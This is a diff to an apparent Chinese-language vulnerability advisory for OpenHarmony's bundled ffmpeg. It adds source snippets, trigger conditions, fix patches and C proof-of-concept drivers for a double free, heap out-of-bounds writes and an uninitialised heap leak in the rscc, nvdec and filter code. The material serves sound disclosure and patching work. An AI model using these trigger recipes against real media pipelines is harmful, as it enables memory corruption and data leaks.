@@ -1823,8 +2144,6 @@ diff --git a/libavcodec/lcldec.c b/libavcodec/lcldec.c
 
 ```
 
-补丁文件：`patches/ffmpeg_lcldec_zlib_tail_disclosure.patch`（内容同上）。
-
 ---
 
 ## ffmpeg-nvdec-sep-ref-doublefree
@@ -1835,25 +2154,151 @@ diff --git a/libavcodec/lcldec.c b/libavcodec/lcldec.c
 |---|---|
 | 组件 | third_party/ffmpeg |
 | 源码文件 | libavcodec/nvdec.c |
-| 关键行号 | 616 |
+| 关键行号 | [599, 612, 613, 614, 615, 616, 624, 625, 626] |
 | CVE 编号 | CVE-2026-64832 |
 | CWE 分类 | CWE-415 |
-| 严重程度 | High（CVSS 3.1 基础分 8.8，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H`） |
-| 评级依据 | 引用计数分离后二次释放 |
 
-> 源码片段：见 `libavcodec/nvdec.c`（关键行号 616）。源码级证据记录：OH ff_nvdec_start_frame_sep_ref (nvdec.c:599) keeps 'ret = AVERROR(ENOMEM); goto fail;' at the decoder_pool exhaustion branch and the trailing 'fail: nvdec_fdd_priv_free(cf); return ret;' block — exactly what upstream removed. Naming-era note: OH uses ff_refstruct_pool_get, upstream patch context shows av_refstruct_pool_get (same API after the ff_->av_ rename); structure equivalent
+> 源码片段（`libavcodec/nvdec.c` 关键行号 [599, 612, 613, 614, 615, 616, 624, 625, 626]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    return ret;
+
+}
+
+int ff_nvdec_start_frame_sep_ref(AVCodecContext *avctx, AVFrame *frame, int has_sep_ref)
+{
+    NVDECContext *ctx = avctx->internal->hwaccel_priv_data;
+    FrameDecodeData *fdd = (FrameDecodeData*)frame->private_ref->data;
+    NVDECFrame *cf;
+    int ret;
+
+    ret = ff_nvdec_start_frame(avctx, frame);
+    if (ret < 0)
+        return ret;
+
+    cf = fdd->hwaccel_priv;
+
+    if (has_sep_ref) {
+        if (!cf->ref_idx_ref) {
+            cf->ref_idx_ref = ff_refstruct_pool_get(ctx->decoder_pool);
+            if (!cf->ref_idx_ref) {
+                av_log(avctx, AV_LOG_ERROR, "No decoder surfaces left\n");
+                ret = AVERROR(ENOMEM);
+                goto fail;
+            }
+        }
+        cf->ref_idx = *cf->ref_idx_ref;
+    } else {
+        ff_refstruct_unref(&cf->ref_idx_ref);
+        cf->ref_idx = cf->idx;
+    }
+
+    return 0;
+fail:
+    nvdec_fdd_priv_free(cf);
+    return ret;
+
+```
 
 ### 2. 漏洞详细描述
 
 nvdec hardware decode: when decoder surfaces are exhausted inside ff_nvdec_start_frame_sep_ref, the error path frees the fdd-owned context that ff_nvdec_start_frame already handed to the frame — double free on a crafted video file with NVDEC.
 
-**触发条件**：crafted video driving NVDEC into the sep_ref pool-exhaustion error path
+**触发条件**：NVIDIA GPU + NVDEC 构建（--enable-cuda-nvcc），解码 crafted H.265 多参考帧视频流并在低 surface 配额下耗尽解码器 surface 池，触发 ff_nvdec_start_frame_sep_ref 的 ENOMEM 错误分支并二次释放已移交 FrameDecodeData 的 cf 上下文。
 
 **影响路径**：NVIDIA 平台产品用 ffmpeg NVDEC 硬解且码流走独立参考帧路径：攻击者以 crafted 视频流耗尽 decoder surface 池命中 sep_ref 错误分支（nvdec.c:612-616 goto fail）→ fail 标签对已移交 FrameDecodeData 的 cf 二次释放（double free）。
 
 ### 3. PoC 源代码
 
-> ⚠️ 本案 PoC 为源码级对照验证，无可执行触发器（原因见下）
+```c
+/*
+ * CVE-2026-64832 运行验证 PoC 驱动 — third_party/ffmpeg nvdec sep_ref 池
+ * 耗尽路径 double-free
+ *
+ * 等价性：OH third_party_ffmpeg(0a0c4dd33c) 的 libavcodec/nvdec.c 与上游
+ * n7.1.1 逐字节一致（diff 为空；ff_refstruct_pool_get 与上游补丁上下文的
+ * av_refstruct_pool_get 为 ff_->av_ 更名同 API，结构等价，见 case.json
+ * oh_source.l4_evidence）。上游修复 4c6217477fc6 删除 sep_ref 错误路径上
+ * 对 fdd 所属上下文的重复释放。
+ *
+ * 触发原理：ff_nvdec_start_frame_sep_ref（nvdec.c:599 起）在解码器 surface
+ * 池耗尽分支保留 `ret = AVERROR(ENOMEM); goto fail;`，而尾部
+ * `fail: nvdec_fdd_priv_free(cf); return ret;` 会再次释放
+ * ff_nvdec_start_frame 已交给帧的 fdd 上下文——double free。
+ *
+ * 用法：./poc_nvdec <输入.hevc> [--low-surfaces]
+ *
+ * 环境门槛（如实申报）：运行级观测需要 NVIDIA GPU + NVDEC 能力构建
+ * （--enable-cuda-nvcc / --enable-cuda-llvm，且宿主存在
+ * /dev/nvidia* 与 libnvidia-encode/decode）。触发流形态：H.265 多参考帧
+ * 序列在低 surface 配置下耗尽 sep_ref 池（上游修复 commit 所述 crafted
+ * video file）。本驱动完成 hwdevice/hwaccel 建链与逐包解码循环，将
+ * avcodec 日志调至 debug 以观测 pool 耗尽与 fail 路径；无 GPU 环境下
+ * 返回明确的环境错误码（exit 5），不冒充复现。
+ *
+ * 判读：ASan/Valgrind 构建下观测 nvdec_fdd_priv_free 的 double-free
+ * （attempting double-free / 重复 unref 同一 fdd 指针）；应用上游
+ * 同型修复后同输入不再走重复释放。
+ */
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#include "libavcodec/avcodec.h"
+#include "libavutil/error.h"
+#include "libavutil/hwcontext.h"
+
+int main(int argc, char **argv)
+{
+    if (argc < 2) { fprintf(stderr, "usage: %s <input.hevc> [--low-surfaces]\n", argv[0]); return 2; }
+
+    int use_hw = 1;
+    AVBufferRef *hw_device_ctx = NULL;
+    if (av_hwdevice_ctx_create(&hw_device_ctx, AV_HWDEVICE_TYPE_CUDA, NULL, NULL, 0) < 0) {
+        fprintf(stderr, "case=nvdec NO_CUDA_DEVICE（本机无 NVIDIA GPU/NVDEC 环境，"
+                        "运行级观测需 GPU 宿主，见文件头"环境门槛"）\n");
+        use_hw = 0;
+    }
+
+    const AVCodec *codec = avcodec_find_decoder(AV_CODEC_ID_HEVC);
+    if (!codec) { fprintf(stderr, "hevc decoder not built\n"); return 3; }
+    AVCodecContext *ctx = avcodec_alloc_context3(codec);
+    if (!ctx) return 4;
+    if (use_hw) {
+        ctx->hw_device_ctx = av_buffer_ref(hw_device_ctx);
+        ctx->hwaccel_flags |= AV_HWACCEL_FLAG_IGNORE_LEVEL;
+    }
+    av_log_set_level(AV_LOG_DEBUG);
+    if (avcodec_open2(ctx, codec, NULL) < 0) { fprintf(stderr, "open failed\n"); return 5; }
+
+    FILE *f = fopen(argv[1], "rb");
+    if (!f) { perror("fopen"); return 6; }
+    AVPacket *packet = av_packet_alloc();
+    AVFrame *frame = av_frame_alloc();
+    int npackets = 0, nframes = 0, last = 0;
+    uint8_t chunk[65536];
+    size_t n;
+    while ((n = fread(chunk, 1, sizeof(chunk), f)) > 0) {
+        /* 简化馈送：按块送包（Annex B 流按块解码足以驱动帧路径） */
+        av_new_packet(packet, (int)n);
+        memcpy(packet->data, chunk, n);
+        last = avcodec_send_packet(ctx, packet);
+        if (last < 0 && last != AVERROR(EAGAIN)) break;
+        npackets++;
+        while (avcodec_receive_frame(ctx, frame) >= 0) nframes++;
+    }
+    fclose(f);
+    printf("case=nvdec packets=%d frames=%d last=%d（%s）\n",
+           npackets, nframes, last,
+           use_hw ? "hw 路径" : "sw 回退路径，非复现口径");
+    av_frame_free(&frame);
+    av_packet_free(&packet);
+    avcodec_free_context(&ctx);
+    if (hw_device_ctx) av_buffer_unref(&hw_device_ctx);
+    return use_hw ? 0 : 5;
+}
+
+```
 
 **PoC 使用方法**：
 源级三侧对照（运行级需 NVIDIA GPU+NVDEC 环境，如实申报）：a) 上游 4c621747 修复 diff；b) OH nvdec.c:599 起 612-616/624-626 为修复前形态；c) 与 n7.1.1 逐字节一致、官方清单含 7.1.1。运行级路径：--enable-cuda-nvcc 构建下 H.265 多参考帧流+低 surfaces 配置耗尽池，ASan/Valgrind 观测 nvdec_fdd_priv_free double-free。
@@ -1862,7 +2307,7 @@ nvdec hardware decode: when decoder surfaces are exhausted inside ff_nvdec_start
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavcodec
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -1884,27 +2329,11 @@ nvdec hardware decode: when decoder surfaces are exhausted inside ff_nvdec_start
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
-回移上游修复（补丁见 `patches/ffmpeg_nvdec_sep_ref_doublefree.patch`）
+回移上游修复 4c6217477fc6（2026-07-04）：删除 sep_ref 错误路径对已移交帧的 fdd 上下文的重复释放，使 fail 路径只返回 ENOMEM 不再调用 nvdec_fdd_priv_free(cf)；保留普通 start_frame 路径行为不变。补丁见 cases/ffmpeg_nvdec_sep_ref_doublefree/patch.diff（镜像 patches/ffmpeg_nvdec_sep_ref_doublefree.patch）。
 
-**修复补丁**（`patches/ffmpeg_nvdec_sep_ref_doublefree.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 --- a/libavcodec/nvdec.c
 +++ b/libavcodec/nvdec.c
@@ -1944,16 +2373,26 @@ nvdec hardware decode: when decoder surfaces are exhausted inside ff_nvdec_start
 | 关键行号 | [102] |
 | CVE 编号 | CVE-2026-66041 |
 | CWE 分类 | CWE-787 |
-| 严重程度 | High（CVSS 3.1 基础分 8.8，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H`） |
-| 评级依据 | 二维码缓冲区重设尺寸后越界写 |
 
-> 源码片段：见 `libavfilter/vf_quirc.c`（关键行号 [102]）。源码级证据记录：OH vf_quirc.c has quirc_resize only in config_input (initial size); filter_frame copies into the quirc buffer with no dimension-change check and QuircContext carries no width/height fields — the exact pre-fix structure upstream 4da9812 changed
+> 源码片段（`libavfilter/vf_quirc.c` 关键行号 [102]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    uint8_t *image;
+
+    /* copy input image to quirc buffer */
+    image = quirc_begin(quirc->quirc, NULL, NULL);
+    av_image_copy_plane(image, inlink->w,
+                        frame->data[0], frame->linesize[0], inlink->w, inlink->h);
+
+    quirc_end(quirc->quirc);
+
+```
 
 ### 2. 漏洞详细描述
 
 vf_quirc filter: a crafted PGS/SUP subtitle whose later frames have dimensions differing from the configured input writes out of bounds of the quirc buffer allocated for the first frame's size (heap OOB write).
 
-**触发条件**：feed a subtitle stream with mismatched frame dimensions through the quirc filter
+**触发条件**：滤镜图包含 quirc 且输入帧尺寸在 config_input 后变化（先 64x64 再 512x512 GRAY8，link 尺寸不变的透传路径亦触发）；filter_frame 不再 quirc_resize 即把新帧拷入按 64x64 分配的缓冲，写越界 4096B quirc 分配。
 
 **影响路径**：前提条件：产品/应用使用 ffmpeg 滤镜图且包含 quirc 滤镜（二维码
 检测场景），且滤镜图存在使 quirc 输入 link 尺寸在配置后变化的路径
@@ -2103,7 +2542,7 @@ int main(int argc, char **argv)
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavfilter
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -2125,22 +2564,6 @@ int main(int argc, char **argv)
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: — 预测不受影响（上游范围不含该基线）
-- [预测] v5.0: — 预测不受影响（上游范围不含该基线）
-- [预测] v5.1: — 预测不受影响（上游范围不含该基线）
-- [预测] v6.0: — 预测不受影响（上游范围不含该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: — 预测不受影响（上游范围不含该基线）
-- [预测] v5.0: — 预测不受影响（上游范围不含该基线）
-- [预测] v5.1: — 预测不受影响（上游范围不含该基线）
-- [预测] v6.0: — 预测不受影响（上游范围不含该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
 回移上游修复 4da9812e 至 master 及各 release 分支（已验证对 OH
@@ -2150,7 +2573,7 @@ link 尺寸不一致时先 quirc_resize 再拷贝。临时缓解：避免在包�
 quirc 的滤镜图中使用会改变链路尺寸的动态路径；对不可信输入
 的滤镜处理置于资源受限环境。
 
-**修复补丁**（`upstream_fix_4da9812.diff`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 diff --git a/libavfilter/vf_quirc.c b/libavfilter/vf_quirc.c
 index 59dc84caa8d4c..d2ba48e7bcbad 100644
@@ -2192,8 +2615,6 @@ index 59dc84caa8d4c..d2ba48e7bcbad 100644
 
 ```
 
-补丁文件：`patches/ffmpeg_quirc_resize_oob.patch`（内容同上）。
-
 ---
 
 ## ffmpeg-rscc-short-deflate-uninit-leak
@@ -2203,14 +2624,65 @@ index 59dc84caa8d4c..d2ba48e7bcbad 100644
 | 项目 | 值 |
 |---|---|
 | 组件 | third_party/ffmpeg |
-| 源码文件 | — |
-| 关键行号 | — |
+| 源码文件 | libavcodec/rscc.c |
+| 关键行号 | [] |
 | CVE 编号 | CVE-2026-70629 |
 | CWE 分类 | CWE-908 |
-| 严重程度 | Medium（CVSS 3.1 基础分 6.5，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:N/A:N`） |
-| 评级依据 | 短 deflate 输出未初始化，泄露堆内容 |
 
-> 源码片段：见 `—`（关键行号 —）。源码级证据记录：rscc.c deflate branch has no 'len < pixel_size' zero-fill (grep zero hits); both upstream fix diffs apply clean
+> 源码片段（`libavcodec/rscc.c` 关键行号 []，摘自案例目录 `source_snippet.txt`）：
+
+```c
+
+        if (tiles_nb < 32)
+            packed_tiles_size = bytestream2_get_byte(gbc);
+        else
+            packed_tiles_size = bytestream2_get_le16(gbc);
+
+        ff_dlog(avctx, "packed tiles of size %lu.\n", packed_tiles_size);
+
+        /* If necessary, uncompress tiles, and hijack the bytestream reader */
+        if (packed_tiles_size != tiles_nb * TILE_SIZE) {
+            uLongf length = tiles_nb * TILE_SIZE;
+
+            if (bytestream2_get_bytes_left(gbc) < packed_tiles_size) {
+                ret = AVERROR_INVALIDDATA;
+                goto end;
+            }
+
+            inflated_tiles = av_malloc(length);
+            if (!inflated_tiles) {
+                ret = AVERROR(ENOMEM);
+                goto end;
+            }
+
+            ret = uncompress(inflated_tiles, &length,
+                             gbc->buffer, packed_tiles_size);
+            if (ret) {
+                av_log(avctx, AV_LOG_ERROR, "Tile deflate error %d.\n", ret);
+                ret = AVERROR_UNKNOWN;
+                goto end;
+            }
+
+            /* Skip the compressed tile section in the main byte reader,
+             * and point it to read the newly uncompressed data */
+            bytestream2_skip(gbc, packed_tiles_size);
+            bytestream2_init(&tiles_gbc, inflated_tiles, length);
+            gbc = &tiles_gbc;
+        }
+    }
+
+    /* Fill in array of tiles, keeping track of how many pixels are updated */
+    for (i = 0; i < tiles_nb; i++) {
+        ctx->tiles[i].x = bytestream2_get_le16(gbc);
+        ctx->tiles[i].w = bytestream2_get_le16(gbc);
+        ctx->tiles[i].y = bytestream2_get_le16(gbc);
+        ctx->tiles[i].h = bytestream2_get_le16(gbc);
+
+        if (pixel_size + ctx->tiles[i].w * (int64_t)ctx->tiles[i].h * ctx->component_size > INT_MAX) {
+            av_log(avctx, AV_LOG_ERROR, "Invalid tile dimensions\n");
+            ret = AVERROR_INVALIDDATA;
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -2222,21 +2694,126 @@ RSCC screen-capture decoder: when the deflate output is shorter than the frame n
 
 ### 3. PoC 源代码
 
-> ⚠️ 本案 PoC 为源码级对照验证，无可执行触发器（原因见下）
+```c
+/*
+ * CVE-2026-70629 运行验证 PoC — third_party/ffmpeg RSCC 短解压未初始化堆披露
+ *
+ * 等价性：OH third_party_ffmpeg(0a0c4dd33c) 的 libavcodec/rscc.c 与上游
+ * n7.1.1 逐字节一致（case.json oh_source.equivalence），本 PoC 在该基线
+ * 构建上执行，结论直接代表 OH 组件。上游修复 cd1f545c/a5fe21a1 以
+ * memset 补零（本文件所附 patch.diff 为缺口侧证据）。
+ *
+ * 触发原理：rscc.c 像素分支在 pixel_size != packed_size 时以
+ * uncompress(ctx->inflated_buf, &len=inflated_size, ...) 解压，实际填充
+ * 仅 len 字节；后续 av_image_copy_plane 仍按 pixel_size 字节拷入输出帧
+ * ——len < pixel_size 的尾部为 av_malloc 未初始化堆内存，随帧对外输出
+ * （未初始化信息泄露，MSan 亦可观测）。
+ *
+ * 判读（确定性差分，无需 MSan）：同一输入解码两次，仅改变分配器填充字节——
+ *   ASAN_OPTIONS=malloc_fill_byte=170:max_malloc_fill_size=200000 ./poc trigger
+ *   ASAN_OPTIONS=malloc_fill_byte=187:max_malloc_fill_size=200000 ./poc trigger
+ * trigger（短解压）两跑帧校验和不同 ⇒ 未初始化堆字节流入输出帧；
+ * control（packed_size==pixel_size 原始路径）两跑校验和一致（无回归）。
+ *
+ * 用法：./poc_rscc trigger|control
+ */
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#include <zlib.h>
+
+#include "libavcodec/avcodec.h"
+#include "libavutil/frame.h"
+#include "libavutil/mem.h"
+
+#define W 64
+#define H 64
+#define COMP 3
+#define PIXEL_SIZE (W * H * COMP) /* 12288 */
+
+static void put_le16(uint8_t *p, unsigned v) { p[0] = v & 0xff; p[1] = (v >> 8) & 0xff; }
+
+static uint64_t fnv1a(const uint8_t *data, size_t n)
+{
+    uint64_t h = 1469598103934665603ULL;
+    for (size_t i = 0; i < n; i++) { h ^= data[i]; h *= 1099511628211ULL; }
+    return h;
+}
+
+int main(int argc, char **argv)
+{
+    if (argc != 2 || (strcmp(argv[1], "trigger") && strcmp(argv[1], "control"))) {
+        fprintf(stderr, "usage: %s trigger|control\n", argv[0]);
+        return 2;
+    }
+    int control = !strcmp(argv[1], "control");
+
+    const AVCodec *codec = avcodec_find_decoder(AV_CODEC_ID_RSCC);
+    if (!codec) { fprintf(stderr, "rscc decoder not built\n"); return 3; }
+    AVCodecContext *ctx = avcodec_alloc_context3(codec);
+    if (!ctx) return 4;
+    ctx->width = W;
+    ctx->height = H;
+    ctx->codec_tag = MKTAG('I', 'S', 'C', 'C');
+    uint8_t extra[4] = {0, 0, 0, 0}; /* (extra[0]>>1)&1 == 0 -> BGR24, component_size 3 */
+    ctx->extradata = (uint8_t *)av_memdup(extra, sizeof(extra));
+    ctx->extradata_size = sizeof(extra);
+    if (avcodec_open2(ctx, codec, NULL) < 0) { fprintf(stderr, "open failed\n"); return 5; }
+
+    /* tiles_nb(1) + tile{x,w,y,h} + packed_size(le16) + data */
+    uint8_t pkt[64 + PIXEL_SIZE];
+    size_t n = 0;
+    put_le16(pkt + n, 1); n += 2;              /* tiles_nb = 1 (<=5: no packed-tile section) */
+    put_le16(pkt + n, 0); n += 2;              /* x */
+    put_le16(pkt + n, W); n += 2;              /* w */
+    put_le16(pkt + n, 0); n += 2;              /* y */
+    put_le16(pkt + n, H); n += 2;              /* h -> pixel_size = 64*64*3 = 12288 */
+
+    if (control) {
+        put_le16(pkt + n, PIXEL_SIZE); n += 2; /* packed_size == pixel_size -> raw path */
+        for (int i = 0; i < PIXEL_SIZE; i++) pkt[n++] = (uint8_t)i;
+    } else {
+        /* 短但合法的 deflate：16 字节全零压缩后约 ~11 字节 << pixel_size */
+        uint8_t src[16] = {0};
+        uLongf clen = sizeof(pkt) - n - 2;
+        uint8_t body[256];
+        uLongf blen = sizeof(body);
+        if (compress2(body, &blen, src, sizeof(src), 9) != Z_OK) return 6;
+        put_le16(pkt + n, (unsigned)blen); n += 2;
+        memcpy(pkt + n, body, blen); n += blen;
+    }
+
+    AVPacket *packet = av_packet_alloc();
+    av_new_packet(packet, (int)n);
+    memcpy(packet->data, pkt, n);
+    if (avcodec_send_packet(ctx, packet) < 0) { fprintf(stderr, "send_packet failed\n"); return 7; }
+    AVFrame *frame = av_frame_alloc();
+    int ret = avcodec_receive_frame(ctx, frame);
+    if (ret < 0) {
+        printf("case=rscc_%s decode_ret=%d (no frame)\n", argv[1], ret);
+    } else {
+        uint64_t sum = fnv1a(frame->data[0], (size_t)frame->height * (size_t)frame->linesize[0]);
+        printf("case=rscc_%s frame=%dx%d checksum=%016llx\n",
+               argv[1], frame->width, frame->height, (unsigned long long)sum);
+    }
+    av_frame_free(&frame);
+    av_packet_free(&packet);
+    avcodec_free_context(&ctx);
+    return 0;
+}
+
+```
 
 **PoC 使用方法**：
 源级三侧对照：a) 上游 cd1f545c/a5fe21a1 修复（上游样本名 rscc_short_deflate_heap_disclosure）；b) OH rscc.c deflate 分支无 len<pixel_size 清零；c) 与 n7.1.1 逐字节一致、官方清单含 7.1.1、diff git apply --check 通过。运行级路径：合法但短的 deflate 输出，MSan 观测 uninit 或对比零填充差分。
-
-**运行结果（2026-12-11，重建库）**：同一输入解码两次，仅改变分配器填充字节——
-`control` 两次校验和同为 `35058dda7af76383`（无回归）；`trigger` 两次分别为
-`26da572f745dbfc3` 与 `31b9a38e0da95a13`，**不一致**，即 av_malloc 的未初始化堆字节
-确实随输出帧外泄。日志：`tools/harness/repro/ffmpeg/evidence/rscc_{control,trigger}_fill{170,187}.log`。
 
 ### 4. 影响分析
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavcodec
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -2258,27 +2835,11 @@ RSCC screen-capture decoder: when the deflate output is shorter than the frame n
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
-回移上游修复（补丁见 `patches/ffmpeg_rscc_short_deflate_uninit_leak.patch`）
+回移上游修复 cd1f545c / a5fe21a1（2026-07-29 / 08-02）：rscc.c 在 zlib/deflate 解压输出短于 pixel_size 时将 inflated_buf 剩余尾部 memset 为 0，避免未初始化堆内容写入输出帧。补丁见 cases/ffmpeg_rscc_short_deflate_uninit_leak/patch.diff（镜像 patches/ffmpeg_rscc_short_deflate_uninit_leak.patch）。
 
-**修复补丁**（`patches/ffmpeg_rscc_short_deflate_uninit_leak.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 diff --git a/libavcodec/rscc.c b/libavcodec/rscc.c
 index 3715e1c6d42a8..5fde30ec35070 100644
@@ -2330,10 +2891,21 @@ index 3715e1c6d42a8..5fde30ec35070 100644
 | 关键行号 | [223] |
 | CVE 编号 | CVE-2026-65706 |
 | CWE 分类 | CWE-787 |
-| 严重程度 | High（CVSS 3.1 基础分 8.8，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H`） |
-| 评级依据 | 尺寸变化后按旧行缓冲读写，堆越界 |
 
-> 源码片段：见 `libavfilter/vf_swaprect.c`（关键行号 [223]）。源码级证据记录：vf_swaprect.c:223 allocates the temp row buffer as av_malloc_array(inlink->w, pixsteps[0]) — plane 0's step only; upstream fix sizes it across all planes (width<<shift * pixstep max, with INT_MAX check). Applies clean
+> 源码片段（`libavfilter/vf_swaprect.c` 关键行号 [223]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    s->desc = av_pix_fmt_desc_get(inlink->format);
+    av_image_fill_max_pixsteps(s->pixsteps, NULL, s->desc);
+    s->nb_planes = av_pix_fmt_count_planes(inlink->format);
+
+    s->temp = av_malloc_array(inlink->w, s->pixsteps[0]);
+    if (!s->temp)
+        return AVERROR(ENOMEM);
+
+    return 0;
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -2359,12 +2931,12 @@ Row-swap temp buffer is sized for plane 0 only; formats where another plane's wi
 四、PoC & Exploit：
 
 无运行级 PoC（上游复现样本名已在修复 commit 标注，可按其构造）；
-证据为三侧源码对照，`patches/ffmpeg_swaprect_temp_row_oob.patch` 为可直接应用的修复。
+证据为三侧源码对照，附件 patch.diff 为可直接应用的修复。
 
 五、修复及缓解措施建议：
 
 回移上游修复 a7e38b61：s->temp 分配改为遍历全部平面取
-宽度×步长最大值（含 INT_MAX 溢出检查）（`patches/ffmpeg_swaprect_temp_row_oob.patch` 即上游
+宽度×步长最大值（含 INT_MAX 溢出检查）（附件 patch.diff 即上游
 原文，对 OH 检出直接适用）。临时缓解：避免在包含 swaprect 的
 滤镜图中处理 NV12 等平面步长不均匀格式的奇数尺寸输入。
 
@@ -2430,16 +3002,15 @@ int main(int argc, char **argv)
     avfilter_graph_create_filter(&sink_ctx, avfilter_get_by_name("buffersink"),
                                  "sink", NULL, NULL, graph);
 
-    /* swaprect: swap 32x32 rect at (0,0) with (32,32) */
-    av_opt_set(swaprect, "w", "32", 0);
-    av_opt_set(swaprect, "h", "32", 0);
-    av_opt_set(swaprect, "x1", "0", 0);
-    av_opt_set(swaprect, "y1", "0", 0);
-    av_opt_set(swaprect, "x2", "32", 0);
-    av_opt_set(swaprect, "y2", "32", 0);
-
+    /* swaprect: swap 32x32 rect at (0,0) with (32,32)
+     *
+     * 选项必须作为创建参数传入（或设到 filter_ctx->priv 上）。此前写成
+     * av_opt_set(swaprect, ...)，那是把滤镜「定义」当上下文用——av_opt_next
+     * 会把 AVFilter 结构体首字段当 AVClass* 解引用，读越界。该 PoC 因此从未
+     * 真正跑通过，这也是它没有对照日志的原因。 */
     AVFilterContext *filter_ctx;
-    avfilter_graph_create_filter(&filter_ctx, swaprect, "swaprect", NULL, NULL, graph);
+    avfilter_graph_create_filter(&filter_ctx, swaprect, "swaprect",
+                                 "w=32:h=32:x1=0:y1=0:x2=32:y2=32", NULL, graph);
     avfilter_link(src_ctx, 0, filter_ctx, 0);
     avfilter_link(filter_ctx, 0, sink_ctx, 0);
     avfilter_graph_config(graph, NULL);
@@ -2477,7 +3048,7 @@ int main(int argc, char **argv)
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavfilter
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -2499,30 +3070,14 @@ int main(int argc, char **argv)
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
 回移上游修复 a7e38b61：s->temp 分配改为遍历全部平面取
-宽度×步长最大值（含 INT_MAX 溢出检查）（`patches/ffmpeg_swaprect_temp_row_oob.patch` 即上游
